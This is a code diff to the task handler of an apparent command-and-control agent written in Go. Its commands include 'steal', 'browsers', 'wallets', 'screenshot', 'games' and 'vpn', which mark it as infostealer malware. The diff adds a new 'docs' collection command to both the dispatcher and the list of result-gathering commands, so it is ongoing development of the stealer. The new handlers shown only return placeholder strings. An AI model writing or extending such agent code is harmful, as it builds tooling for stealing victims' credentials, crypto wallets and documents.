@@ -426,6 +426,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = signatureInfo()
 	case "update":
 		payload, herr = a.doUpdate()
+	case "docs":
+		payload, herr = "docs", error(nil)
 	case "vpn":
 		payload, herr = "vpn", error(nil)
 	case "games":
@@ -454,7 +456,7 @@ func (a *Agent) handle(t *c2.Task) {
 	res := c2.Result{TaskID: t.ID}
 	if herr != nil {
 		res.Error = herr.Error()
-	} else if t.Cmd == "screenshot" || t.Cmd == "steal" || t.Cmd == "browsers" || t.Cmd == "wallets" || t.Cmd == "games" || t.Cmd == "vpn" {
+	} else if t.Cmd == "screenshot" || t.Cmd == "steal" || t.Cmd == "browsers" || t.Cmd == "wallets" || t.Cmd == "games" || t.Cmd == "vpn" || t.Cmd == "docs" {
 		var parts []string
 		var perr error
 		switch t.Cmd {
@@ -470,6 +472,8 @@ func (a *Agent) handle(t *c2.Task) {
 			payload, herr = signatureInfo()
 		case "update":
 			payload, herr = a.doUpdate()
+		case "docs":
+			payload, herr = "docs", error(nil)
 		case "vpn":
 			payload, herr = "vpn", error(nil)
 		case "games":
